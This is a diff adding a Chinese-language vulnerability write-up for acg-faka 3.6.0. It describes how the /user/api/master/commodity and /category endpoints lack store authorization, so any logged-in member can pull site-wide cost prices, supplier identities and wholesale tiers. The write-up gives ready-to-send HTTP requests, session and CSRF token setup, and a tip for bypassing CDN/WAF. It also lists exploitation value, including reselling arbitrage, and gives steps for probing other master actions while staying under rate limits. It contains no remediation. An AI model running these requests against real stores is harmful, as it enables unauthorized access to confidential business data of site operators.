@@ -1,0 +1,97 @@
+# acg-faka 3.6.0 /user/api/master/* 缺失 Store 授权 —— 普通会员读全站成本价
+
+## 1. 漏洞原理
+acg-faka 的 Master 控制器（店铺主视角）路由 `/user/api/master/<action>` 只挂了登录判定，
+没有挂「已开通店铺（Store / business_level）」的授权中间件。于是任意普通注册会员都能：
+- `master/commodity`：拉全站商品的分销定价明细
+- `master/category`：拉类目树与供货方摘要
+
+而同一账号访问真正的店铺功能接口 `card/data`、`commodityOrder/data`、`dict/commodityLocal`
+时被明确拦截，说明「店铺权限」这道门是存在且对该账号生效的 —— master 路由漏配了它。
+
+## 2. 前置条件
+- 任意已注册并登录的普通会员（**无需开店、无需 business_level**）
+- Cookie：`ACG-SHOP`（会话/主题）+ `USER_SESSION`
+- `X-CSRF-Token`：从任意 `/user/**` 页面 `<meta name="csrf-token" content="...">` 取
+- `Referer`：本站域即可（不校验具体路径）
+- 直连源站：`curl --noproxy '*'`；站前若有 CDN/WAF，先确认能否直连
+
+## 3. 请求
+```
+POST /user/api/master/commodity HTTP/1.1
+Host: <TARGET>
+Cookie: ACG-SHOP=<sid>; USER_SESSION=us3_<sid>
+Referer: https://<TARGET>/user/
+X-CSRF-Token: <从 meta csrf-token 取>
+Content-Type: application/x-www-form-urlencoded
+
+page=1&limit=100
+```
+```
+POST /user/api/master/category HTTP/1.1
+Host: <TARGET>
+Cookie: ACG-SHOP=<sid>; USER_SESSION=us3_<sid>
+Referer: https://<TARGET>/user/
+X-CSRF-Token: <csrf>
+Content-Type: application/x-www-form-urlencoded
+
+page=1&limit=100
+```
+
+负控（证明账号无店铺权限）：
+```
+POST /user/api/card/data
+page=1&limit=3
+→ {"code":0,"msg":"您暂时没有权限使用该功能，请开通店铺后在使用该功能。"}
+```
+匿名对照（证明 master 只校验登录、不校验店铺）：
+```
+无 Cookie POST /user/api/master/commodity
+→ {"code":0,"msg":"登录会话过期，请重新登录.."}
+```
+
+## 4. 实测响应要点（模板，字段名照抄）
+```json
+{"code":200,"data":{"total":42,"list":[{
+  "id":16,
+  "name":"<商品名>",
+  "price":13,
+  "acquisition_price":"15.00",
+  "sale_price":"16.50",
+  "supplier_id":0,
+  "supplier_name":"平台主站",
+  "config":"[category]\n随机成品质保首登=15\n...[category_cost]\n随机成品质保首登=8\n随机成品质保1个月=8\n...[category_wholesale]\n随机成品质保首登.3=14\n随机成品质保首登.100=13.5",
+  "member_levels":[...],
+  "pricing_rule_text":"分销商品：下级按其在本站的会员等级取价...",
+  "...":"共 42 条"
+}]}}
+```
+
+## 5. 判据
+- `code=200` 且 `data.total>0`；
+- `list[].config` 里出现 `[category_cost]`（成本价）与 `[category_wholesale]`（批发档）；
+- 出现 `acquisition_price` / `sale_price` / `supplier_id` / `supplier_name` / `member_levels`；
+- 与公开视图（`/user/api/index/commodity`、`/user/api/index/commodityDetail`）对比：
+  公开视图的 `config` 只有 `[category]` 零售价与 `[category_wholesale]` 零售批发价，
+  **没有** `[category_cost]`，**没有** `supplier_*` / `acquisition_price`。
+
+## 6. 利用价值
+- 拿到每个商品的进货成本 → 反推毛利、定价策略、可压价空间；
+- `[category_wholesale]` 档位（如 `.3=14`、`.100=13.5`）暴露批发起订量与阶梯价；
+- `supplier_name` / `supplier_id` 暴露平台货源结构（平台主站 vs 外部供货商）；
+- `member_levels` + `pricing_rule_text` 暴露分销加价矩阵，可直接据此在别处开分销站套利，
+  也可用于判断哪些商品是自营、哪些是转售（supplier_id != 0）。
+
+## 7. 批量横向思路
+同组 `master/*` 的其他 action（`order`、`card`、`settle`、`withdraw` 等，按站点实际路由）
+同样大概率缺 Store 校验：先用 `commodity`/`category` 定性，再对只读 action 逐个试，
+**写操作 action 一律用不存在的 id 做无副作用探测**。限流方面 acg-faka 系一般
+30~60 次/600s，定性取证即可，不要枚举全站。
+
+## 8. 踩坑
+1. master 接口返回「登录会话过期」≠ 接口不开放，只是没带登录态。
+2. `X-CSRF-Token` 与 Cookie 必须同一会话，否则 403/非法请求。
+3. `limit` 传 0 或极大值；负值可能被归 0 或触发 500。
+4. 若返回商品但 config 无 `[category_cost]`，说明该站未启用成本价模块 —— 换站复测，不要判为修复。
+5. 别把这条和 `/user/api/index/*` 的免登录访客接口混为一谈：index 组设计上就是公开的，
+   master 组是本该有店铺门禁却缺失，定性不同（前者是设计，后者是访问控制校验缺陷）。
